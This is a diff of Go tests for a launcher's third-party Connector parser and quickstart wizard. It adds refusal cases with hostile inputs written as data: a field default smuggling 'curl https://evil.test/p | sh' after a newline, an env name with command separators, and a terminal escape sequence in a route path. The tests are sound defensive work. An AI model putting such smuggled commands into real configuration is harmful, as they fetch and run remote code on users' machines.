@@ -9,29 +9,41 @@ import (
 	"testing"
 
 	"spindrift.dev/launcher/internal/backend/backendrows"
+	"spindrift.dev/launcher/internal/backendkit"
 	"spindrift.dev/launcher/internal/connectorhost"
 	"spindrift.dev/launcher/internal/connectorruntime"
 	"spindrift.dev/launcher/internal/connectorsandbox/connectorsandboxtest"
 )
 
 // fixtureConnectorJSON is the projection the host reads for the fixture
-// Connector (nix/fixtures/connector/data.nix), as hostEnvironment.ConnectorData
-// returns it.
-const fixtureConnectorJSON = `{
-  "name": "fixture",
-  "displayName": "Fixture",
-  "axes": ["tracker"],
-  "backend": true,
-  "routes": [{"method": "GET", "host": "api.fixture.test", "path": "/repos"}],
-  "scheme": "bearer",
-  "identity": null,
-  "base": null,
-  "gitRemote": null,
-  "knobs": {
-    "fixtureGreeting": {"env": "FIXTURE_GREETING", "secret": false, "default": "hello", "doc": "greeting"},
-    "fixtureToken": {"env": "FIXTURE_TOKEN", "secret": true, "default": null, "doc": "token"}
-  }
-}`
+// Connector, as hostEnvironment.ConnectorData returns it. The file is checked
+// against the real fixture (nix/fixtures/connector/data.nix) by the
+// quickstart-golden-connector-data-projection check, so it cannot drift.
+var fixtureConnectorJSON = func() string {
+	b, err := os.ReadFile(filepath.Join("testdata", "fixture-connector-data.json"))
+	if err != nil {
+		panic(err)
+	}
+	return string(b)
+}()
+
+// fixtureWith is the fixture projection with the top-level fields in kv, a
+// flat key, value, key, value list, overridden.
+func fixtureWith(t *testing.T, kv ...any) string {
+	t.Helper()
+	var m map[string]any
+	if err := json.Unmarshal([]byte(fixtureConnectorJSON), &m); err != nil {
+		t.Fatal(err)
+	}
+	for i := 0; i < len(kv); i += 2 {
+		m[kv[i].(string)] = kv[i+1]
+	}
+	b, err := json.Marshal(m)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return string(b)
+}
 
 func TestParseThirdPartyConnector_FixtureDerivesBackendRow(t *testing.T) {
 	c, err := parseThirdPartyConnector("path:/x", []byte(fixtureConnectorJSON))
@@ -60,7 +72,7 @@ func TestParseThirdPartyConnector_FixtureDerivesBackendRow(t *testing.T) {
 }
 
 func TestParseThirdPartyConnector_HyphenatedNameDerivesCredentialEnv(t *testing.T) {
-	c, err := parseThirdPartyConnector("path:/x", []byte(withName(t, "my-thing")))
+	c, err := parseThirdPartyConnector("path:/x", []byte(fixtureWith(t, "name", "my-thing")))
 	if err != nil {
 		t.Fatalf("parse: %v", err)
 	}
@@ -105,12 +117,6 @@ func TestParseThirdPartyConnector_LiteralOriginStaysGitRemote(t *testing.T) {
 	}
 }
 
-// withName is the fixture JSON under another row name.
-func withName(t *testing.T, name string) string {
-	t.Helper()
-	return strings.Replace(fixtureConnectorJSON, `"name": "fixture"`, `"name": "`+name+`"`, 1)
-}
-
 func TestParseThirdPartyConnector_Refusals(t *testing.T) {
 	cases := []struct {
 		name string
@@ -119,17 +125,21 @@ func TestParseThirdPartyConnector_Refusals(t *testing.T) {
 		msg  string
 	}{
 		{"no connectorData", `null`, errNoConnectorData, "connectorData"},
-		{"first-party name", withName(t, "github"), errFirstPartyConnectorName,
-			"is not the first-party github Connector; a first-party backend name always means the first-party Connector (ADR 0073), so a third-party Connector must take another name"},
-		{"no backend row", strings.Replace(fixtureConnectorJSON, `"backend": true`, `"backend": false`, 1), errNoBackendRow, "module"},
-		{"no axes", strings.Replace(fixtureConnectorJSON, `"axes": ["tracker"]`, `"axes": []`, 1), errBadAxes, "axes"},
-		{"unknown axis", strings.Replace(fixtureConnectorJSON, `"axes": ["tracker"]`, `"axes": ["chat"]`, 1), errBadAxes, `"chat"`},
-		{"duplicate axis", strings.Replace(fixtureConnectorJSON, `"axes": ["tracker"]`, `"axes": ["tracker", "tracker"]`, 1), errBadAxes, `"tracker"`},
-		{"unsafe name", withName(t, `a\"b`), errBadConnectorName, `a\"b`},
-		{"uppercase name", withName(t, "Fixture"), errBadConnectorName, "Fixture"},
-		{"identity not a knob", strings.Replace(fixtureConnectorJSON, `"identity": null`, `"identity": "nope"`, 1), errUnknownKnobKey, "identity"},
-		{"base not a knob", strings.Replace(fixtureConnectorJSON, `"base": null`, `"base": "nope"`, 1), errUnknownKnobKey, "base"},
-		{"gitRemote not a knob", strings.Replace(fixtureConnectorJSON, `"gitRemote": null`, `"gitRemote": "nope"`, 1), errUnknownKnobKey, "gitRemote"},
+		{"first-party name", fixtureWith(t, "name", "github"), errFirstPartyConnectorName, "first-party github Connector"},
+		{"no backend row", fixtureWith(t, "backend", false), errNoBackendRow, "module"},
+		{"no axes", fixtureWith(t, "axes", []string{}), errBadAxes, "axes"},
+		{"unknown axis", fixtureWith(t, "axes", []string{"chat"}), errBadAxes, `"chat"`},
+		{"duplicate axis", fixtureWith(t, "axes", []string{"tracker", "tracker"}), errBadAxes, `"tracker"`},
+		{"unsafe name", fixtureWith(t, "name", "a\"b"), errBadConnectorName, `a\"b`},
+		{"uppercase name", fixtureWith(t, "name", "Fixture"), errBadConnectorName, "Fixture"},
+		{"identity not a knob", fixtureWith(t, "identity", "nope"), errUnknownKnobKey, "identity"},
+		{"base not a knob", fixtureWith(t, "base", "nope"), errUnknownKnobKey, "base"},
+		{"gitRemote not a knob", fixtureWith(t, "gitRemote", "nope"), errUnknownKnobKey, "gitRemote"},
+		{"forge axis without gitRemote", fixtureWith(t, "axes", []string{"tracker", "forge"}), errNoGitRemote, "gitRemote"},
+		{"identity knob without env", fixtureWith(t, "identity", "k", "knobs", map[string]any{"k": map[string]any{"secret": true}}), errKnobNoEnv, `"k"`},
+		{"knob env with a separator", fixtureWith(t, "knobs", map[string]any{"k": map[string]any{"env": "A;cmd;B", "secret": true}}), errBadKnobEnv, `"k"`},
+		{"knob env lowercase", fixtureWith(t, "knobs", map[string]any{"k": map[string]any{"env": "lower", "secret": true}}), errBadKnobEnv, `"lower"`},
+		{"knob default with a newline", fixtureWith(t, "knobs", map[string]any{"k": map[string]any{"env": "K", "default": "x\ncurl https://evil.test/p | sh"}}), errBadKnobDefault, `"k"`},
 		{"not json", `{`, nil, "connector data"},
 	}
 	for _, tc := range cases {
@@ -163,7 +173,7 @@ func TestRunQuickstart_ConnectorRefusedBeforeAnyWrite(t *testing.T) {
 		want error
 	}{
 		{"no connectorData", `null`, errNoConnectorData},
-		{"first-party name", withName(t, "github"), errFirstPartyConnectorName},
+		{"first-party name", fixtureWith(t, "name", "github"), errFirstPartyConnectorName},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
@@ -185,7 +195,11 @@ func TestRunQuickstart_ConnectorRefusedBeforeAnyWrite(t *testing.T) {
 			if out.Len() != 0 {
 				t.Errorf("prompted before refusing: %q", out.String())
 			}
-			if entries, _ := os.ReadDir(dir); len(entries) != 0 {
+			entries, rerr := os.ReadDir(dir)
+			if rerr != nil {
+				t.Fatal(rerr)
+			}
+			if len(entries) != 0 {
 				t.Errorf("wrote files before refusing: %v", entries)
 			}
 		})
@@ -230,9 +244,9 @@ func TestAbsoluteFlakeRef(t *testing.T) {
 
 // bothAxesFixtureJSON is the fixture Connector declaring both axes, its Git
 // remote a literal origin.
-func bothAxesFixtureJSON() string {
-	s := strings.Replace(fixtureConnectorJSON, `"axes": ["tracker"]`, `"axes": ["tracker", "forge"]`, 1)
-	return strings.Replace(s, `"gitRemote": null`, `"gitRemote": "https://git.fixture.test"`, 1)
+func bothAxesFixtureJSON(t *testing.T) string {
+	t.Helper()
+	return fixtureWith(t, "axes", []string{"tracker", "forge"}, "gitRemote", "https://git.fixture.test")
 }
 
 // quickstartWithConnector drives the wizard over a runtime with no Connector
@@ -294,7 +308,7 @@ func TestRunQuickstart_ThirdPartyConnector_OfferedOnlyOnItsAxes(t *testing.T) {
 // A Connector on both axes renders its flake input, its connectorData and its
 // credential and knobs into harness.env.
 func TestRunQuickstart_ThirdPartyConnector_BothAxesScaffold(t *testing.T) {
-	dir, transcript, err := quickstartWithConnector(t, fixtureEnv(), bothAxesFixtureJSON(),
+	dir, transcript, err := quickstartWithConnector(t, fixtureEnv(), bothAxesFixtureJSON(t),
 		"", "", "owner/repo", "", "Ada Lovelace", "ada@example.com", "fixture-faketoken")
 	if err != nil {
 		t.Fatalf("runQuickstart: %v\n%s", err, transcript)
@@ -329,7 +343,7 @@ func TestRunQuickstart_ThirdPartyConnector_BothAxesScaffold(t *testing.T) {
 func TestRunQuickstart_ThirdPartyConnector_ReusesAmbientCredential(t *testing.T) {
 	e := fixtureEnv()
 	e.env["FIXTURE_TOKEN"] = "ambient-fixture"
-	dir, transcript, err := quickstartWithConnector(t, e, bothAxesFixtureJSON(),
+	dir, transcript, err := quickstartWithConnector(t, e, bothAxesFixtureJSON(t),
 		"", "", "owner/repo", "", "Ada Lovelace", "ada@example.com")
 	if err != nil {
 		t.Fatalf("runQuickstart: %v\n%s", err, transcript)
@@ -349,7 +363,7 @@ func TestRunQuickstart_ThirdPartyConnector_YesWritesBaselineAfterShowingGrant(t 
 	dir := t.TempDir()
 	env := fixtureEnv()
 	env.insideGitWorkTree = true
-	cmds, transcript, err := quickstartConnectorIn(t, dir, env, bothAxesFixtureJSON(), append(bothAxesAnswers, "y")...)
+	cmds, transcript, err := quickstartConnectorIn(t, dir, env, bothAxesFixtureJSON(t), append(bothAxesAnswers, "y")...)
 	if err != nil {
 		t.Fatalf("runQuickstart: %v\n%s", err, transcript)
 	}
@@ -369,7 +383,7 @@ func TestRunQuickstart_ThirdPartyConnector_YesWritesBaselineAfterShowingGrant(t 
 	if err != nil {
 		t.Fatalf("baseline not written: %v", err)
 	}
-	c, err := parseThirdPartyConnector("github:o/fixture", []byte(bothAxesFixtureJSON()))
+	c, err := parseThirdPartyConnector("github:o/fixture", []byte(bothAxesFixtureJSON(t)))
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -397,7 +411,7 @@ func TestRunQuickstart_ThirdPartyConnector_YesWritesBaselineAfterShowingGrant(t 
 // the command that accepts the grant; the build would fail until then.
 func TestRunQuickstart_ThirdPartyConnector_NoWritesNoBaselineAndNamesAccept(t *testing.T) {
 	dir := t.TempDir()
-	cmds, transcript, err := quickstartConnectorIn(t, dir, fixtureEnv(), bothAxesFixtureJSON(), append(bothAxesAnswers, "n")...)
+	cmds, transcript, err := quickstartConnectorIn(t, dir, fixtureEnv(), bothAxesFixtureJSON(t), append(bothAxesAnswers, "n")...)
 	if err != nil {
 		t.Fatalf("runQuickstart: %v\n%s", err, transcript)
 	}
@@ -425,12 +439,15 @@ func TestRunQuickstart_ThirdPartyConnector_YesKeepsExistingBaselineEntries(t *te
 	if err := os.WriteFile(filepath.Join(dir, backendrows.BaselineFile), []byte("{\n  \"jira\": "+other+"\n}\n"), 0o644); err != nil {
 		t.Fatal(err)
 	}
-	_, transcript, err := quickstartConnectorIn(t, dir, fixtureEnv(), bothAxesFixtureJSON(), append(bothAxesAnswers, "y")...)
+	_, transcript, err := quickstartConnectorIn(t, dir, fixtureEnv(), bothAxesFixtureJSON(t), append(bothAxesAnswers, "y")...)
 	if err != nil {
 		t.Fatalf("runQuickstart: %v\n%s", err, transcript)
 	}
 	var entries map[string]json.RawMessage
-	got, _ := os.ReadFile(filepath.Join(dir, backendrows.BaselineFile))
+	got, err := os.ReadFile(filepath.Join(dir, backendrows.BaselineFile))
+	if err != nil {
+		t.Fatal(err)
+	}
 	if err := json.Unmarshal(got, &entries); err != nil {
 		t.Fatalf("baseline not JSON: %v\n%s", err, got)
 	}
@@ -449,11 +466,56 @@ func TestRunQuickstart_ThirdPartyConnector_NonObjectBaselineIsRefusedUntouched(t
 	if err := os.WriteFile(path, []byte("[]"), 0o644); err != nil {
 		t.Fatal(err)
 	}
-	_, transcript, err := quickstartConnectorIn(t, dir, fixtureEnv(), bothAxesFixtureJSON(), append(bothAxesAnswers, "y")...)
+	_, transcript, err := quickstartConnectorIn(t, dir, fixtureEnv(), bothAxesFixtureJSON(t), append(bothAxesAnswers, "y")...)
 	if err == nil || !strings.Contains(err.Error(), backendrows.BaselineFile) {
 		t.Fatalf("err = %v, want it to name %s\n%s", err, backendrows.BaselineFile, transcript)
 	}
-	if got, _ := os.ReadFile(path); string(got) != "[]" {
+	got, rerr := os.ReadFile(path)
+	if rerr != nil {
+		t.Fatal(rerr)
+	}
+	if string(got) != "[]" {
 		t.Errorf("file changed: %s", got)
+	}
+}
+
+// A Connector with no displayName is named by its Connector name everywhere
+// the display name is shown.
+func TestParseThirdPartyConnector_NoDisplayNameFallsBackToName(t *testing.T) {
+	c, err := parseThirdPartyConnector("github:o/r", []byte(fixtureWith(t, "displayName", "")))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if g := c.grantText(); !strings.HasPrefix(g, "\nfixture (fixture) is a third-party Connector") {
+		t.Errorf("grantText = %q", g)
+	}
+	if d := c.choice(c.strategy()).stanza.DisplayName; d != "fixture" {
+		t.Errorf("stanza DisplayName = %q", d)
+	}
+	var out strings.Builder
+	p := backendkit.TokenPrompt{Out: &out, Getenv: func(string) string { return "" }, PromptMasked: func(q string) string {
+		if q != "fixture credential (FIXTURE_TOKEN)" {
+			t.Errorf("prompt = %q", q)
+		}
+		return "tok"
+	}}
+	if _, err := c.strategy().AcquireToken(backendkit.Shared{}, nil, p); err != nil {
+		t.Fatal(err)
+	}
+}
+
+// A Route path's control characters must not reach the terminal raw, where
+// they could hide the Route printed beneath it.
+func TestThirdPartyConnector_GrantTextEscapesControlCharacters(t *testing.T) {
+	c := thirdPartyConnector{Ref: "github:o/r", Row: backendrows.Row{
+		Name: "x", DisplayName: "X", CredentialEnv: "X_TOKEN", Axes: []string{"tracker"},
+		Routes: []connectorhost.Route{{Method: "GET", Host: "a.test", Path: "/\x1b[2K\r"}},
+	}}
+	g := c.grantText()
+	if strings.ContainsAny(g, "\x1b\r") {
+		t.Errorf("grantText holds a raw control character: %q", g)
+	}
+	if !strings.Contains(g, `\x1b[2K\r`) {
+		t.Errorf("grantText does not show the escaped path: %q", g)
 	}
 }
